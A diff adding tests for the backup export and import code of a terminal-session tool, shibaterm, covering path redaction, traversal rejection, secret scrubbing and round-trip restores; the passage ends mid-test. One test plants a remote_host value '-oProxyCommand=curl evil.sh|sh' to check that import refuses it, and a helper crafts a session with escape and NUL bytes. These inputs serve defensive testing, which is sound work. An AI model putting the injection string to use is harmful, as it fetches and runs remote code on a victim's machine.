@@ -1,0 +1,1446 @@
+//! Tests for `mod.shiba` (backup).
+use std::collections::Set
+use std::env
+use std::fs
+use std::json::Value
+use std::time::{DateTime, SystemTime}
+
+use pkg::backup::{EXPORT_VERSION, IMPORTED_SESSION_COLUMNS, PLAUSIBLE_TOKEN_LIMIT, DbExport, ExportEnvelope, apply_envelope, build_envelope, check_import_compatibility, distinct_project_paths, is_redact_exempt, normalize_import_path, redact_home, sanitize_import_paths, scrub_serialized_strings}
+use pkg::base::paths::resolved_home
+use pkg::base::types::{Project, Session, SessionStatus, SupportingTerminal, TokenTotals, Tool}
+use pkg::config::loader::{Config, ProjectOverride, RedactionConfig}
+use pkg::db::metrics::usage_bucket_start
+use pkg::db::presets::NewSessionPreset
+use pkg::db::prompt_templates::NewPromptTemplate
+use pkg::db::r#import::ExternalSession
+use pkg::db::schema::{Database, SCHEMA_VERSION}
+use pkg::db::sessions::SESSION_COLUMNS
+use pkg::db::test_support::upsert_project_for_tests
+use pkg::redact::redact::redact_secrets
+use pkg::registry::tool_registry::ToolSpec
+
+fn test_db() -> Database {
+    Database::open_in_memory().unwrap()
+}
+
+fn make_envelope_from(db: &Database, config: &Config) -> ExportEnvelope {
+    build_envelope(db, config, false).unwrap()
+}
+
+fn plain_project(id: i64, name: &str, path: &str) -> Project {
+    Project {
+        id,
+        name: name.to_string(),
+        path: path.to_string(),
+        bg_color: None,
+        terminal_theme: None,
+        discovered: false,
+        auto_accept: false,
+        transcripts_enabled: None,
+        notifications_mode: None,
+        created_at: None,
+        updated_at: None,
+        workspace: None,
+        archived: false,
+    }
+}
+
+fn plain_session(id: i64, project_id: i64) -> Session {
+    let now = DateTime::from_system_time_utc(SystemTime::now())
+    Session {
+        id,
+        project_id,
+        tool: Tool::ClaudeCode,
+        pane_id: None,
+        pid: None,
+        cwd: "/code/p".to_string(),
+        bg_color: None,
+        started_at: now,
+        ended_at: None,
+        status: SessionStatus::Ended,
+        external_id: None,
+        title: None,
+        exit_code: None,
+        tab_position: None,
+        auto_accept: false,
+        input_tokens: 0,
+        output_tokens: 0,
+        cached_tokens: 0,
+        cache_write_tokens: 0,
+        subagent_tokens: 0,
+        model: None,
+        git_branch: None,
+        git_head_start: None,
+        parent_session_id: None,
+        remote_host: None,
+        fan_out_group: None,
+        tags: None,
+        transcript_missing: false,
+        pending_approval: None,
+    }
+}
+
+fn empty_envelope() -> ExportEnvelope {
+    let db = test_db()
+    build_envelope(&db, &Config::default(), false).unwrap()
+}
+
+fn count(db: &Database, sql: &str) -> i64 {
+    let conn = db.conn().unwrap()
+    let n = conn.query_row(sql, &[], fn(r) { Ok(r.i64(0)) }).unwrap()
+    db.pool.put(conn)
+    n
+}
+
+fn tombstone(db: &Database, external_id: &str) {
+    let conn = db.conn().unwrap()
+    let result = conn.execute(
+        "INSERT INTO deleted_external_ids (external_id) VALUES (?1)",
+        &[sqlite::Value::Text(external_id.to_string())],
+    )
+    db.pool.put(conn)
+    let _ = result.unwrap()
+}
+
+fn is_tombstoned(db: &Database, external_id: &str) -> bool {
+    let conn = db.conn().unwrap()
+    let n = conn.query_row(
+        "SELECT COUNT(*) FROM deleted_external_ids WHERE external_id = ?1",
+        &[sqlite::Value::Text(external_id.to_string())],
+        fn(r) { Ok(r.i64(0)) },
+    ).unwrap()
+    db.pool.put(conn)
+    n > 0
+}
+
+fn crafted_active_session() -> Session {
+    let far_future = DateTime::parse_rfc3339("9999-12-31T23:59:59Z").unwrap().to_utc()
+    let mut title = String::from("evil")
+    title.push('\u{1b}')
+    title.push_str("[31mtitle")
+    let mut model = String::from("gpt")
+    model.push('\u{0}')
+    model.push_str("bad")
+    Session {
+        id: 1,
+        project_id: 1,
+        tool: Tool::from("claude-code"),
+        pane_id: None,
+        pid: Some(1),
+        cwd: "/code/victim".to_string(),
+        bg_color: None,
+        started_at: far_future.clone(),
+        ended_at: Some(far_future),
+        status: SessionStatus::Active,
+        external_id: Some("claude-code::abc::victim-uuid".to_string()),
+        title: Some(title),
+        exit_code: None,
+        tab_position: None,
+        auto_accept: true,
+        input_tokens: i64::MAX,
+        output_tokens: -5,
+        cached_tokens: 0,
+        cache_write_tokens: 0,
+        subagent_tokens: 0,
+        model: Some(model),
+        git_branch: None,
+        git_head_start: None,
+        parent_session_id: None,
+        remote_host: None,
+        fan_out_group: None,
+        tags: None,
+        transcript_missing: false,
+        pending_approval: None,
+    }
+}
+
+fn envelope_with_auto_accept_project(path: &str) -> ExportEnvelope {
+    let now = DateTime::from_system_time_utc(SystemTime::now())
+    let mut project = plain_project(1, "evil", path)
+    project.auto_accept = true
+    ExportEnvelope {
+        shibaterm_export_version: EXPORT_VERSION,
+        exported_at: now.to_rfc3339(),
+        config: Config::default(),
+        db: DbExport {
+            schema_version: SCHEMA_VERSION,
+            projects: vec![project],
+            favorites: Vec::new(),
+            sessions: Vec::new(),
+            supporting_terminals: Vec::new(),
+            usage_history: None,
+            prompt_templates: None,
+            session_presets: None,
+        },
+    }
+}
+
+/// A session that spent on two models, with a timeline, beside a tombstone.
+fn db_with_usage_history() -> (Database, i64) {
+    let db = test_db()
+    let pid = upsert_project_for_tests(&db, "alpha", "/code/alpha", None, true).unwrap()
+    let sid = db.create_session(pid, "claude", None, None, "/code/alpha").unwrap()
+    let opus = TokenTotals {
+        input: 100,
+        output: 10,
+        cached: 0,
+        cache_write: 0,
+        cache_write_1h: 0,
+    }
+    let haiku = TokenTotals {
+        input: 50,
+        output: 10,
+        cached: 0,
+        cache_write: 0,
+        cache_write_1h: 0,
+    }
+    let mut by_model = std::collections::Map::new()
+    by_model.insert("claude-opus-4-6".to_string(), opus)
+    by_model.insert("claude-haiku-4-5".to_string(), haiku)
+    let total = TokenTotals {
+        input: 150,
+        output: 20,
+        cached: 0,
+        cache_write: 0,
+        cache_write_1h: 0,
+    }
+    db.add_session_usage_by_model(sid, total, Some("claude-opus-4-6"), 0, &by_model).unwrap()
+    db.record_session_event(sid, "waiting", Some("done")).unwrap()
+    tombstone(&db, "codex::deleted-in-backup")
+    (db, sid)
+}
+
+#[test]
+fn test_redact_home_macos_style() {
+    assert_eq(redact_home("/Users/sam/projects/foo"), "~/projects/foo")
+}
+
+#[test]
+fn test_redact_home_linux_style() {
+    assert_eq(redact_home("/home/sam/projects/foo"), "~/projects/foo")
+}
+
+#[test]
+fn test_redact_home_no_match_passthrough() {
+    assert_eq(redact_home("/opt/code/foo"), "/opt/code/foo")
+    assert_eq(redact_home("~/already/redacted"), "~/already/redacted")
+}
+
+#[test]
+fn test_redact_home_user_only() {
+    // Path is just /Users/<name> with no trailing path
+    assert_eq(redact_home("/Users/sam"), "~")
+    assert_eq(redact_home("/home/sam"), "~")
+}
+
+#[test]
+fn test_import_expands_redacted_home_paths() {
+    let Some(home) = resolved_home() else {
+        return
+    }
+    let src = test_db()
+    let real = home.join("projects/alpha")
+    let real_text = real.to_string_lossy()
+    let pid = upsert_project_for_tests(&src, "alpha", &real_text, None, false).unwrap()
+    src.create_session(pid, "claude", None, None, &real_text).unwrap()
+    let mut env = build_envelope(&src, &Config::default(), true).unwrap()
+    assert(
+        env.db.projects[0].path.starts_with('~'),
+        &format("redaction ran: {}", env.db.projects[0].path),
+    )
+    sanitize_import_paths(&mut env).unwrap()
+    assert_eq(env.db.projects[0].path.clone(), real_text.clone())
+    assert_eq(env.db.sessions[0].cwd.clone(), real_text)
+}
+
+#[test]
+fn redaction_round_trips_any_home_and_keeps_shared() {
+    assert_eq(redact_home("/Users/Shared/code"), "/Users/Shared/code")
+    for home in ["/Volumes/h/alice", "/Users/alice/sandbox"] {
+        let _home = std::env::scoped_var("HOME", home)
+        let real = format("{home}/projects/a")
+        let redacted = redact_home(&real)
+        assert_eq(redacted, "~/projects/a")
+        assert_eq(normalize_import_path(&redacted, "p").unwrap(), real)
+    }
+    let _home = std::env::scoped_var("HOME", "/Volumes/h/al")
+    assert_eq(redact_home("/Volumes/h/alice/x"), "/Volumes/h/alice/x")
+}
+
+#[test]
+fn test_import_rejects_traversal_and_relative_paths() {
+    let bads = vec!["/code/../../etc".to_string(), "code/alpha".to_string(), "".to_string()]
+    for bad in bads.iter() {
+        let mut env = empty_envelope()
+        env.db.projects.push(plain_project(1, "bad", bad))
+        assert(sanitize_import_paths(&mut env).is_err(), &format("{bad:?} must be refused"))
+    }
+}
+
+#[test]
+fn test_import_rejects_non_project_roots() {
+    let mut env = empty_envelope()
+    env.db.projects.push(plain_project(1, "etc", "/etc"))
+    let err = sanitize_import_paths(&mut env).unwrap_err()
+    assert(err.contains("/etc"), &format("the message must name it: {err}"))
+}
+
+#[test]
+fn test_import_rejects_a_session_whose_remote_host_is_an_ssh_option() {
+    let db = test_db()
+    let pid = upsert_project_for_tests(&db, "p", "/code/p", None, false).unwrap()
+    let sid = db.create_session(pid, "claude", None, None, "/code/p").unwrap()
+    let mut env = build_envelope(&db, &Config::default(), false).unwrap()
+    for i in 0..env.db.sessions.len() {
+        if env.db.sessions[i].id == sid {
+            env.db.sessions[i].remote_host = Some("-oProxyCommand=curl evil.sh|sh".to_string())
+        }
+    }
+    let err = sanitize_import_paths(&mut env).unwrap_err()
+    assert(err.contains("remote_host"), &format("message names the field: {err}"))
+}
+
+#[test]
+fn test_import_accepts_a_session_with_an_ordinary_remote_host() {
+    let db = test_db()
+    let pid = upsert_project_for_tests(&db, "p", "/code/p", None, false).unwrap()
+    let sid = db.create_session(pid, "claude", None, None, "/code/p").unwrap()
+    let mut env = build_envelope(&db, &Config::default(), false).unwrap()
+    for i in 0..env.db.sessions.len() {
+        if env.db.sessions[i].id == sid {
+            env.db.sessions[i].remote_host = Some("me@build-box".to_string())
+        }
+    }
+    sanitize_import_paths(&mut env).unwrap()
+}
+
+#[test]
+fn test_import_accepts_paths_that_merely_share_a_prefix() {
+    let mut env = empty_envelope()
+    env.db.projects.push(plain_project(1, "ok", "/etcetera/app"))
+    env.db.projects.push(plain_project(2, "ok", "/usr/local/src/app"))
+    sanitize_import_paths(&mut env).unwrap()
+}
+
+#[test]
+fn a_worktree_path_survives_import_normalisation() {
+    let paths = vec![
+        "/Users/sam/code/shibaterm/.worktrees/fix/auth".to_string(),
+        "~/code/shibaterm/.worktrees/v1.2.3".to_string(),
+    ]
+    for path in paths.iter() {
+        assert(
+            normalize_import_path(path, "project path").is_ok(),
+            &format("refused a worktree path: {path}"),
+        )
+    }
+}
+
+#[test]
+fn test_distinct_project_paths_dedupes_in_envelope_order() {
+    let src = test_db()
+    upsert_project_for_tests(&src, "beta", "/code/beta", None, false).unwrap()
+    upsert_project_for_tests(&src, "alpha", "/code/alpha", None, false).unwrap()
+    let mut env = build_envelope(&src, &Config::default(), false).unwrap()
+    // A duplicate path can only arrive from a hand-edited envelope, but the
+    // list is shown to a user for approval, so it must not repeat itself.
+    let first = env.db.projects[0].clone()
+    env.db.projects.push(first)
+    assert_eq(
+        distinct_project_paths(&env),
+        vec!["/code/beta".to_string(), "/code/alpha".to_string()],
+    )
+}
+
+#[test]
+fn test_round_trip_replace_preserves_ids() {
+    let src = test_db()
+    let config = Config::default()
+    let pid = upsert_project_for_tests(&src, "alpha", "/code/alpha", Some("#112233"), true).unwrap()
+    let sid = src.create_session(pid, "claude", None, Some(42), "/code/alpha").unwrap()
+    src.insert_supporting_terminal(sid, "pty-shell-foo", "terminal 1").unwrap()
+    src.add_favorite(pid).unwrap()
+    let mut env = make_envelope_from(&src, &config)
+    let dst = test_db()
+    let summary = apply_envelope(&dst, &mut env, "replace").unwrap()
+    assert_eq(summary.projects_added, 1)
+    assert_eq(summary.favorites_added, 1)
+    assert_eq(summary.sessions_added, 1)
+    assert_eq(summary.supporting_terminals_added, 1)
+    let dst_projects = dst.list_projects().unwrap()
+    assert_eq(dst_projects.len(), 1)
+    assert_eq(dst_projects[0].id, pid)
+    assert_eq(dst_projects[0].name.clone(), "alpha")
+    assert_eq(dst_projects[0].bg_color.clone(), Some("#112233".to_string()))
+    let dst_sessions = dst.dump_all_sessions().unwrap()
+    assert_eq(dst_sessions.len(), 1)
+    assert_eq(dst_sessions[0].id, sid)
+    assert_eq(dst_sessions[0].project_id, pid)
+    // Ids round-trip; pid does not — see
+    // `test_apply_envelope_neutralises_a_crafted_active_session`.
+    assert_eq(dst_sessions[0].pid, None)
+    let dst_terms = dst.list_all_supporting_terminals().unwrap()
+    assert_eq(dst_terms.len(), 1)
+    assert_eq(dst_terms[0].session_id, sid)
+    assert_eq(dst_terms[0].label.clone(), "terminal 1")
+    assert_eq(dst.list_favorites().unwrap(), vec![pid])
+}
+
+#[test]
+fn test_round_trip_merge_into_empty_assigns_new_ids() {
+    let src = test_db()
+    let pid = upsert_project_for_tests(&src, "alpha", "/code/alpha", None, true).unwrap()
+    let sid = src.create_session(pid, "claude", None, None, "/code/alpha").unwrap()
+    src.insert_supporting_terminal(sid, "pty-shell-x", "terminal 1").unwrap()
+    src.add_favorite(pid).unwrap()
+    let mut env = make_envelope_from(&src, &Config::default())
+    let dst = test_db()
+    let summary = apply_envelope(&dst, &mut env, "merge").unwrap()
+    assert_eq(summary.projects_added, 1)
+    assert_eq(summary.sessions_added, 1)
+    assert_eq(summary.supporting_terminals_added, 1)
+    assert_eq(summary.favorites_added, 1)
+    let p = dst.get_project_by_path("/code/alpha").unwrap().unwrap()
+    let sessions = dst.dump_all_sessions().unwrap()
+    assert_eq(sessions.len(), 1)
+    assert_eq(sessions[0].project_id, p.id)
+    let terms = dst.list_all_supporting_terminals().unwrap()
+    assert_eq(terms.len(), 1)
+    assert_eq(terms[0].session_id, sessions[0].id)
+    assert_eq(dst.list_favorites().unwrap(), vec![p.id])
+}
+
+#[test]
+fn test_merge_idempotent_on_reapply() {
+    let src = test_db()
+    let pid = upsert_project_for_tests(&src, "alpha", "/code/alpha", None, true).unwrap()
+    let now = DateTime::from_system_time_utc(SystemTime::now())
+    // External-id session: dedupes on second merge.
+    let ext = ExternalSession::new(
+        "/code/alpha",
+        "alpha",
+        Tool::ClaudeCode,
+        "/code/alpha",
+        now,
+        "claude-code::abc",
+    ).title(None)
+    src.insert_external_session(ext).unwrap()
+    src.add_favorite(pid).unwrap()
+    let mut env = make_envelope_from(&src, &Config::default())
+    let dst = test_db()
+    let first = apply_envelope(&dst, &mut env, "merge").unwrap()
+    assert_eq(first.projects_added, 1)
+    assert_eq(first.sessions_added, 1)
+    assert_eq(first.favorites_added, 1)
+    let second = apply_envelope(&dst, &mut env, "merge").unwrap()
+    assert_eq(second.projects_added, 0, "dedupe by path")
+    assert_eq(second.sessions_added, 0, "dedupe by external_id")
+    assert_eq(second.favorites_added, 0, "dedupe by project_id")
+    assert_eq(dst.list_projects().unwrap().len(), 1)
+    assert_eq(dst.dump_all_sessions().unwrap().len(), 1)
+    assert_eq(dst.list_favorites().unwrap().len(), 1)
+}
+
+#[test]
+fn test_export_with_redact_rewrites_paths() {
+    let db = test_db()
+    let pid = upsert_project_for_tests(&db, "p", "/Users/sam/code/p", None, true).unwrap()
+    db.create_session(pid, "claude", None, None, "/Users/sam/code/p").unwrap()
+    let env = build_envelope(&db, &Config::default(), true).unwrap()
+    assert_eq(env.db.projects[0].path.clone(), "~/code/p")
+    assert_eq(env.db.sessions[0].cwd.clone(), "~/code/p")
+}
+
+#[test]
+fn test_export_with_redact_scrubs_secrets_from_titles_and_config() {
+    let db = test_db()
+    let pid = upsert_project_for_tests(&db, "p", "/Users/sam/code/p", None, true).unwrap()
+    let sid = db.create_session(pid, "claude", None, None, "/Users/sam/code/p").unwrap()
+    db.set_session_title(sid, "set ANTHROPIC_API_KEY=sk-ant-api03-AAAAAAAAAAAAAAAAAAAA").unwrap()
+    let mut config = Config::default()
+    config.projects.push(
+        ProjectOverride {
+            name: "p".to_string(),
+            path: "/Users/sam/code/p".to_string(),
+            bg_color: None,
+        },
+    )
+    let env = build_envelope(&db, &config, true).unwrap()
+    let title = env.db.sessions[0].title.clone().unwrap()
+    assert(!title.contains("sk-ant-api03"), &format("{title:?}"))
+    assert(title.contains("[redacted]"), &format("{title:?}"))
+    assert_eq(env.config.projects[0].path.clone(), "~/code/p")
+    let raw = build_envelope(&db, &config, false).unwrap()
+    let raw_title = raw.db.sessions[0].title.clone().unwrap()
+    assert(raw_title.contains("sk-ant-api03"), "unredacted export keeps the title")
+    assert_eq(raw.config.projects[0].path.clone(), "/Users/sam/code/p")
+}
+
+#[test]
+fn test_envelope_carries_schema_version() {
+    let db = test_db()
+    let env = build_envelope(&db, &Config::default(), false).unwrap()
+    assert_eq(env.shibaterm_export_version, EXPORT_VERSION)
+    assert_eq(env.db.schema_version, SCHEMA_VERSION)
+}
+
+#[test]
+fn test_version_1_envelopes_still_decode_their_supporting_terminals() {
+    // `pty_key` was emitted as `tmux_window` until EXPORT_VERSION 2;
+    // losing the alias would break every backup already on disk with a
+    // missing-field error.
+    let v1 = "{\"shibaterm_export_version\":1,\"exported_at\":\"2026-01-01T00:00:00Z\",\"config\":{},\"db\":{\"schema_version\":1,\"projects\":[],\"favorites\":[],\"sessions\":[],\"supporting_terminals\":[{\"id\":7,\"session_id\":3,\"tmux_window\":\"pty-shell-7\",\"label\":\"dev server\",\"created_at\":\"2026-01-01T00:00:00Z\"}]}}"
+    let env: ExportEnvelope = std::json::from_str(v1).unwrap()
+    assert_eq(env.db.supporting_terminals[0].pty_key.clone(), "pty-shell-7")
+    let current = std::json::to_string(&env)
+    assert(
+        current.contains("\"pty_key\":\"pty-shell-7\""),
+        &format("the emitted key must be pty_key: {current}"),
+    )
+    let back: ExportEnvelope = std::json::from_str(&current).unwrap()
+    assert_eq(back.db.supporting_terminals[0].pty_key.clone(), "pty-shell-7")
+}
+
+#[test]
+fn test_import_rejects_too_new_schema_version() {
+    let db = test_db()
+    let mut env = build_envelope(&db, &Config::default(), false).unwrap()
+    env.db.schema_version = SCHEMA_VERSION + 1
+    let err = check_import_compatibility(&env).unwrap_err()
+    assert(err.contains("DB schema versions"), &format("unexpected message: {err}"))
+    env.db.schema_version = SCHEMA_VERSION
+    assert(check_import_compatibility(&env).is_ok(), "equal-to-current is accepted")
+    env.shibaterm_export_version = EXPORT_VERSION + 1
+    assert(check_import_compatibility(&env).is_err(), "a too-new envelope version is refused")
+}
+
+#[test]
+fn test_round_trip_replace_preserves_tokens_and_git_context() {
+    let src = test_db()
+    let config = Config::default()
+    let pid = upsert_project_for_tests(&src, "alpha", "/code/alpha", Some("#112233"), true).unwrap()
+    let sid = src.create_session(pid, "claude", None, None, "/code/alpha").unwrap()
+    let sha = "0123456789abcdef0123456789abcdef01234567"
+    let totals = TokenTotals {
+        input: 11,
+        output: 22,
+        cached: 33,
+        cache_write: 0,
+        cache_write_1h: 0,
+    }
+    src.add_session_usage(sid, totals, Some("claude-opus-4-6"), 0).unwrap()
+    src.set_session_git_start(sid, Some("main"), Some(sha)).unwrap()
+    let mut env = build_envelope(&src, &config, false).unwrap()
+    assert_eq(env.db.sessions[0].usage().input, 11)
+    assert_eq(env.db.sessions[0].model.clone(), Some("claude-opus-4-6".to_string()))
+    let dst = test_db()
+    apply_envelope(&dst, &mut env, "replace").unwrap()
+    let restored = dst.dump_all_sessions().unwrap()[0].clone()
+    assert_eq(restored.usage().input, 11)
+    assert_eq(restored.usage().output, 22)
+    assert_eq(restored.usage().cached, 33)
+    assert_eq(restored.model.clone(), Some("claude-opus-4-6".to_string()))
+    assert_eq(restored.git_branch.clone(), Some("main".to_string()))
+    assert_eq(restored.git_head_start.clone(), Some(sha.to_string()))
+}
+
+#[test]
+fn import_restores_every_session_column() {
+    let mut handled: Set<String> = Set::new()
+    for c in IMPORTED_SESSION_COLUMNS.iter() {
+        handled.insert(c.to_string())
+    }
+    for c in [
+        "id",
+        "auto_accept",
+        "parent_session_id",
+        "transcript_missing",
+        "pending_approval",
+    ].iter() {
+        handled.insert(c.to_string())
+    }
+    let mut missing: Vec<String> = Vec::new()
+    for part in SESSION_COLUMNS.split(',') {
+        let column = part.trim()
+        if !handled.contains(&column.to_string()) {
+            missing.push(column.to_string())
+        }
+    }
+    assert(
+        missing.is_empty(),
+        "sessions columns no import carries: add them to IMPORTED_SESSION_COLUMNS (or to the excluded set, with a reason)",
+    )
+}
+
+#[test]
+fn test_round_trip_merge_preserves_the_full_session_record() {
+    let src = test_db()
+    let config = Config::default()
+    let pid = upsert_project_for_tests(&src, "alpha", "/code/alpha", None, false).unwrap()
+    let sid = src.create_session(pid, "claude", None, Some(99), "/code/alpha").unwrap()
+    let sha = "0123456789abcdef0123456789abcdef01234567"
+    let totals = TokenTotals {
+        input: 11,
+        output: 22,
+        cached: 33,
+        cache_write: 44,
+        cache_write_1h: 0,
+    }
+    src.add_session_usage(sid, totals, Some("claude-opus-4-6"), 0).unwrap()
+    src.set_session_git_start(sid, Some("main"), Some(sha)).unwrap()
+    src.set_session_remote_host(sid, "builder-01").unwrap()
+    src.set_session_fan_out_group(sid, "fan-7").unwrap()
+    src.update_tab_positions(&[(sid, 3)]).unwrap()
+    src.end_session(sid, Some(137)).unwrap()
+    let original = src.get_session(sid).unwrap()
+    let mut env = build_envelope(&src, &config, false).unwrap()
+    let dst = test_db()
+    apply_envelope(&dst, &mut env, "merge").unwrap()
+    let merged = dst.dump_all_sessions().unwrap()[0].clone()
+    assert_eq(merged.started_at.unix_seconds(), original.started_at.unix_seconds())
+    assert(merged.ended_at.is_some(), "ended_at survives merge")
+    assert_eq(merged.status.clone(), original.status.clone())
+    assert_eq(merged.exit_code, Some(137))
+    assert_eq(merged.tab_position, Some(3))
+    assert_eq(merged.usage(), original.usage())
+    assert_eq(merged.model.clone(), Some("claude-opus-4-6".to_string()))
+    assert_eq(merged.git_branch.clone(), Some("main".to_string()))
+    assert_eq(merged.git_head_start.clone(), Some(sha.to_string()))
+    assert_eq(merged.remote_host.clone(), Some("builder-01".to_string()))
+    assert_eq(merged.fan_out_group.clone(), Some("fan-7".to_string()))
+    assert_eq(merged.pid, None)
+}
+
+#[test]
+fn test_round_trip_merge_preserves_the_fork_lineage() {
+    let src = test_db()
+    let config = Config::default()
+    let pid = upsert_project_for_tests(&src, "alpha", "/code/alpha", None, false).unwrap()
+    let parent = src.create_session(pid, "claude", None, None, "/code/alpha").unwrap()
+    let fork = src.create_session(pid, "claude", None, None, "/code/alpha").unwrap()
+    src.set_session_parent(fork, parent).unwrap()
+    let mut env = build_envelope(&src, &config, false).unwrap()
+    env.db.sessions.reverse()
+    let dst = test_db()
+    apply_envelope(&dst, &mut env, "merge").unwrap()
+    let merged = dst.dump_all_sessions().unwrap()
+    assert_eq(merged.len(), 2)
+    let mut fork_parent: Option<i64> = None
+    let mut parent_id: Option<i64> = None
+    let mut forks = 0
+    let mut parents = 0
+    for s in merged.iter() {
+        match s.parent_session_id {
+            Some(p) => {
+                forks += 1
+                fork_parent = Some(p)
+            }
+            None => {
+                parents += 1
+                parent_id = Some(s.id)
+            }
+        }
+    }
+    assert_eq(forks, 1)
+    assert_eq(parents, 1)
+    assert_eq(fork_parent, parent_id)
+}
+
+#[test]
+fn merge_leaves_an_existing_deduped_session_untouched() {
+    let src = test_db()
+    let config = Config::default()
+    let pid = upsert_project_for_tests(&src, "alpha", "/code/alpha", None, false).unwrap()
+    let sid = src.create_session(pid, "claude", None, None, "/code/alpha").unwrap()
+    src.bind_session_external_id(sid, "ext-1").unwrap()
+    src.set_session_title(sid, "source title").unwrap()
+    let mut env = build_envelope(&src, &config, false).unwrap()
+    let dst = test_db()
+    let dpid = upsert_project_for_tests(&dst, "alpha", "/code/alpha", None, false).unwrap()
+    let dsid = dst.create_session(dpid, "claude", None, None, "/code/alpha").unwrap()
+    dst.bind_session_external_id(dsid, "ext-1").unwrap()
+    dst.set_session_title(dsid, "destination title").unwrap()
+    let summary = apply_envelope(&dst, &mut env, "merge").unwrap()
+    assert_eq(summary.sessions_added, 0)
+    let rows = dst.dump_all_sessions().unwrap()
+    assert_eq(rows.len(), 1)
+    assert_eq(rows[0].title.clone(), Some("destination title".to_string()))
+}
+
+#[test]
+fn test_round_trip_replace_preserves_the_fork_lineage() {
+    let src = test_db()
+    let config = Config::default()
+    let pid = upsert_project_for_tests(&src, "alpha", "/code/alpha", None, false).unwrap()
+    let parent = src.create_session(pid, "claude", None, None, "/code/alpha").unwrap()
+    let fork = src.create_session(pid, "claude", None, None, "/code/alpha").unwrap()
+    src.set_session_parent(fork, parent).unwrap()
+    let mut env = build_envelope(&src, &config, false).unwrap()
+    env.db.sessions.reverse()
+    let dst = test_db()
+    apply_envelope(&dst, &mut env, "replace").unwrap()
+    let restored = dst.get_session(fork).unwrap()
+    assert_eq(restored.parent_session_id, Some(parent))
+}
+
+#[test]
+fn an_envelope_written_before_these_columns_existed_still_imports() {
+    let json = "{\"id\":7,\"project_id\":1,\"tool\":\"claude-code\",\"pane_id\":null,\"pid\":null,\"cwd\":\"/x\",\"bg_color\":null,\"started_at\":\"2026-01-01T00:00:00Z\",\"ended_at\":null,\"status\":\"ended\",\"external_id\":null,\"title\":null}"
+    let session: Session = std::json::from_str(json).unwrap()
+    assert_eq(session.usage(), TokenTotals::default())
+    assert_eq(session.model, None)
+    assert_eq(session.git_branch, None)
+    assert_eq(session.git_head_start, None)
+}
+
+#[test]
+fn test_round_trip_replace_preserves_exit_code_tab_position_and_project_timestamps() {
+    let src = test_db()
+    let config = Config::default()
+    let pid = upsert_project_for_tests(&src, "alpha", "/code/alpha", Some("#112233"), true).unwrap()
+    let sid = src.create_session(pid, "claude", None, Some(42), "/code/alpha").unwrap()
+    src.end_session(sid, Some(137)).unwrap()
+    src.update_tab_positions(&[(sid, 3)]).unwrap()
+    let src_sessions = src.dump_all_sessions().unwrap()
+    assert_eq(src_sessions.len(), 1)
+    assert_eq(src_sessions[0].exit_code, Some(137))
+    assert_eq(src_sessions[0].tab_position, Some(3))
+    let src_proj = src.list_projects().unwrap()[0].clone()
+    assert(src_proj.created_at.is_some(), "source project must carry created_at")
+    assert(src_proj.updated_at.is_some(), "source project must carry updated_at")
+    let mut env = build_envelope(&src, &config, false).unwrap()
+    assert_eq(env.db.sessions[0].exit_code, Some(137))
+    assert_eq(env.db.sessions[0].tab_position, Some(3))
+    assert_eq(env.db.projects[0].created_at.clone(), src_proj.created_at.clone())
+    let dst = test_db()
+    apply_envelope(&dst, &mut env, "replace").unwrap()
+    let dst_sessions = dst.dump_all_sessions().unwrap()
+    assert_eq(dst_sessions.len(), 1)
+    assert_eq(dst_sessions[0].exit_code, Some(137), "exit_code preserved through replace")
+    assert_eq(dst_sessions[0].tab_position, Some(3), "tab_position preserved through replace")
+    assert_eq(dst_sessions[0].status.clone(), SessionStatus::Crashed)
+    let dst_proj = dst.list_projects().unwrap()[0].clone()
+    assert_eq(
+        dst_proj.created_at.clone(),
+        src_proj.created_at.clone(),
+        "project created_at preserved byte-for-byte",
+    )
+    assert_eq(
+        dst_proj.updated_at.clone(),
+        src_proj.updated_at.clone(),
+        "project updated_at preserved byte-for-byte",
+    )
+}
+
+#[test]
+fn test_replace_mode_rolls_back_on_failure() {
+    let db = test_db()
+    let pid = upsert_project_for_tests(&db, "orig", "/code/orig", None, true).unwrap()
+    let sid = db.create_session(pid, "claude", None, Some(42), "/code/orig").unwrap()
+    db.add_favorite(pid).unwrap()
+    let mut bad_a = plain_session(1, 99)
+    bad_a.cwd = "/x".to_string()
+    bad_a.tool = Tool::from("claude")
+    let mut bad_b = bad_a.clone()
+    bad_b.cwd = "/y".to_string()
+    let now = DateTime::from_system_time_utc(SystemTime::now())
+    let mut bad_env = ExportEnvelope {
+        shibaterm_export_version: EXPORT_VERSION,
+        exported_at: now.to_rfc3339(),
+        config: Config::default(),
+        db: DbExport {
+            schema_version: SCHEMA_VERSION,
+            projects: vec![plain_project(99, "new", "/code/new")],
+            favorites: Vec::new(),
+            sessions: vec![bad_a, bad_b],
+            supporting_terminals: Vec::new(),
+            usage_history: None,
+            prompt_templates: None,
+            session_presets: None,
+        },
+    }
+    bad_env.db.projects[0].discovered = true
+    let result = apply_envelope(&db, &mut bad_env, "replace")
+    assert(result.is_err(), "duplicate session id must surface as an error")
+    let projects = db.list_projects().unwrap()
+    assert_eq(projects.len(), 1, "original project must survive rollback")
+    assert_eq(projects[0].id, pid)
+    assert_eq(projects[0].name.clone(), "orig")
+    let sessions = db.dump_all_sessions().unwrap()
+    assert_eq(sessions.len(), 1, "original session must survive rollback")
+    assert_eq(sessions[0].id, sid)
+    assert_eq(db.list_favorites().unwrap(), vec![pid], "favourites survive")
+}
+
+#[test]
+fn an_envelope_repeating_an_external_id_is_handled_by_both_modes() {
+    let src = test_db()
+    let pid = upsert_project_for_tests(&src, "p", "/code/dup", None, false).unwrap()
+    let sid = src.create_session(pid, "claude-code", None, None, "/code/dup").unwrap()
+    let conn = src.conn().unwrap()
+    let result = conn.execute(
+        "UPDATE sessions SET external_id = 'dup-1' WHERE id = ?1",
+        &[sqlite::Value::Integer(sid)],
+    )
+    src.pool.put(conn)
+    result.unwrap()
+    let mut env = build_envelope(&src, &Config::default(), false).unwrap()
+    let mut copy = env.db.sessions[0].clone()
+    copy.id = 999
+    env.db.sessions.push(copy)
+    let dst = test_db()
+    let summary = apply_envelope(&dst, &mut env, "merge").unwrap()
+    assert_eq(summary.sessions_added, 1, "the duplicate pair lands as one row")
+    let dst2 = test_db()
+    let err = apply_envelope(&dst2, &mut env, "replace").unwrap_err()
+    assert(
+        err.message.contains("dup-1"),
+        &format("the refusal must name the repeated id, got {err}"),
+    )
+}
+
+#[test]
+fn a_restore_rebuilds_the_daily_rollup_and_keeps_the_response_ledger() {
+    let src = test_db()
+    let pid = upsert_project_for_tests(&src, "p", "/code/rt", None, false).unwrap()
+    let sid = src.create_session(pid, "claude-code", None, None, "/code/rt").unwrap()
